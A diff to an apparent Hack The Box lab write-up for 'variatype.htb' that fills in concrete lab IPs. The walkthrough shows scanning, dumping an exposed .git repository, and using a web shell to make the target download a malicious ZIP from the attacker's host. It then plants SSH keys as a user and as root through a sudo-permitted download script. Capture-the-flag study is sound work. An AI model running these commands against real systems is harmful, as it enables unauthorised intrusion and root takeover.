@@ -199,16 +199,16 @@
         <li>Flags redacted. Authorised lab environment only.</li>
       </ul>
     </div>
-    <p><strong>Target:</strong> <code>variatype.htb</code>, <code>portal.variatype.htb</code> (<code>&lt;TARGET_IP&gt;</code>)<br>
+    <p><strong>Target:</strong> <code>variatype.htb</code>, <code>portal.variatype.htb</code> (<code>10.129.202.93</code>)<br>
 <strong>Attack Path:</strong> Exposed <code>.git</code> → Unreachable commit credentials → designspace file-write RCE → ZIP filename injection (<code>steve</code>) → <code>sudo</code> Python script abuse (<code>root</code>)</p>
 <hr />
 
     <section id="s1-enumeration-and-recon" class="card">
       <h2>1. Enumeration and recon</h2>
       <p>We begin with a full TCP port scan against the target to identify open ports and services:</p>
-      <pre><code>nmap -Pn -T4 --open -p- --min-rate=1000 -oN nmap_initial &lt;TARGET_IP&gt;</code></pre>
+      <pre><code>nmap -Pn -T4 --open -p- --min-rate=1000 -oN nmap_initial 10.129.202.93</code></pre>
       <p>Ports <code>22</code> (SSH) and <code>80</code> (HTTP) are open. Accessing the web server resolves to <code>variatype.htb</code>, and web/vhost enumeration uncovers <code>portal.variatype.htb</code>. Both hostnames are added to <code>/etc/hosts</code>:</p>
-      <pre><code>echo "&lt;TARGET_IP&gt; variatype.htb portal.variatype.htb" | sudo tee -a /etc/hosts</code></pre>
+      <pre><code>echo "10.129.202.93 variatype.htb portal.variatype.htb" | sudo tee -a /etc/hosts</code></pre>
       <p>Web enumeration on <code>portal.variatype.htb</code> reveals a login portal and an exposed <code>/.git/</code> directory. We dump the repository locally and inspect commit history and reflogs to locate removed credentials:</p>
       <pre><code>git-dumper http://portal.variatype.htb/.git ~/htb/variatype/git-dump
 cd ~/htb/variatype/git-dump
@@ -276,11 +276,11 @@ with zipfile.ZipFile('evil.zip', 'w') as z:
 "
 
 python3 -m http.server 80</code></pre>
-      <pre><code>curl -s "http://portal.variatype.htb/files/cmd.php?cmd=curl -o /dev/shm/evil.zip http://&lt;ATTACKER_IP&gt;/evil.zip"
+      <pre><code>curl -s "http://portal.variatype.htb/files/cmd.php?cmd=curl -o /dev/shm/evil.zip http://10.10.14.6/evil.zip"
 curl -s "http://portal.variatype.htb/files/cmd.php?cmd=ls -la /opt/font-tools/"
 curl -s "http://portal.variatype.htb/files/cmd.php?cmd=cat /etc/crontab"</code></pre>
       <p>Once the scheduled task processes the archive, the injected command runs and our key is installed. We SSH in as <code>steve</code> and read the user flag:</p>
-      <pre><code>ssh -i ~/htb/variatype/steve_key steve@&lt;TARGET_IP&gt;
+      <pre><code>ssh -i ~/htb/variatype/steve_key steve@10.129.202.93
 cat ~/user.txt
 # Flag: ################</code></pre>
     </section>
@@ -293,8 +293,8 @@ cat ~/user.txt
       <p>The rule allows running <code>install_validator.py</code> as root with any arguments (note the wildcard <code>*</code>). Analyzing the script shows it takes a URL argument, downloads the referenced "validator" file, and installs (writes) it to its target location, all with root privileges. We abuse exactly that retrieve-and-install behavior: host our root SSH public key over HTTP and point the script at it, so the key is planted in <code>/root/.ssh/authorized_keys</code>. The sudo configuration is what enables the escalation: passwordless execution, a wildcard argument, and a script that performs privileged file writes from an attacker-supplied URL:</p>
       <pre><code>ssh-keygen -t ed25519 -f ~/htb/variatype/root_key -N "" -C "root@htb"
 python3 -m http.server 9999</code></pre>
-      <pre><code>sudo /usr/bin/python3 /opt/font-tools/install_validator.py http://&lt;ATTACKER_IP&gt;:9999
-ssh -i ~/htb/variatype/root_key root@&lt;TARGET_IP&gt;
+      <pre><code>sudo /usr/bin/python3 /opt/font-tools/install_validator.py http://10.10.14.6:9999
+ssh -i ~/htb/variatype/root_key root@10.129.202.93
 cat /root/root.txt
 # Flag: ################</code></pre>
     </section>
